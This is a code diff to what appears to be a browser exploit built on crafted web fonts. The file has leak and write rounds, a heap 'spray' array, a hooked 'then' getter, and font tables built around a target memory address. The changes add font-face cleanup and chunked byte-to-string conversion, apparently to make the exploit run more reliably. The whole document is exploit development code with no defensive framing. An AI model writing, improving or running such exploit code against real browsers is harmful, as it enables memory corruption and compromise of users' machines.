@@ -51,6 +51,14 @@ function addFamily(family, unicodeRange) {
   return face;
 }
 
+function removeFace(face) {
+  try {
+    if (face && typeof document !== 'undefined' && document.fonts && typeof document.fonts.delete === 'function') {
+      document.fonts.delete(face);
+    }
+  } catch (e) {}
+}
+
 function canvasContext() {
   const canvas = typeof OffscreenCanvas !== 'undefined'
     ? new OffscreenCanvas(10, 10)
@@ -67,7 +75,14 @@ function measure(family, sizePx, text = 'a') {
 //#region Table
 function bytesToFlatString(bytes) {
   let s = '';
-  for (let i = 0; i < bytes.length; i += 1) s += String.fromCharCode(bytes[i]);
+  const CHUNK = 207;
+  for (let start = 0; start < bytes.length; start += CHUNK) {
+    const end = Math.min(start + CHUNK, bytes.length);
+    let part = '';
+    for (let i = start; i < end; i += 1) part += String.fromCharCode(bytes[i]);
+    part.charCodeAt(end - start - 1);
+    s += part;
+  }
   s.charCodeAt(bytes.length - 1);
   return s;
 }
@@ -125,7 +140,7 @@ function runLeakRound(config) {
   const family = 'galberik_2_0_fake_font_leak';
   const bytes = buildTableBytes({ buffer: 0, cap: 0, size: 0 });
   const spray = [];
-  addFamily(family, null);
+  const face = addFamily(family, null);
   let triggered = false;
 
   installThenGetter(() => {
@@ -147,6 +162,7 @@ function runLeakRound(config) {
     measure(family, 10);
   } finally {
     restoreThenGetter();
+    removeFace(face);
   }
 
   let hit = null;
@@ -210,7 +226,7 @@ function runWriteRound(target, from, to, config) {
   const family = `galberik_2_0_fake_font_write_${writeFamilyCounter += 1}`;
   const bytes = buildTableBytes({ buffer: BigInt(target), cap: 1, size: 0 });
   const spray = [];
-  addFamily(family, range);
+  const face = addFamily(family, range);
   let triggered = false;
 
   installThenGetter(() => {
@@ -232,6 +248,7 @@ function runWriteRound(target, from, to, config) {
     measure(family, 10);
   } finally {
     restoreThenGetter();
+    removeFace(face);
   }
 
   const targetBig = BigInt(target);
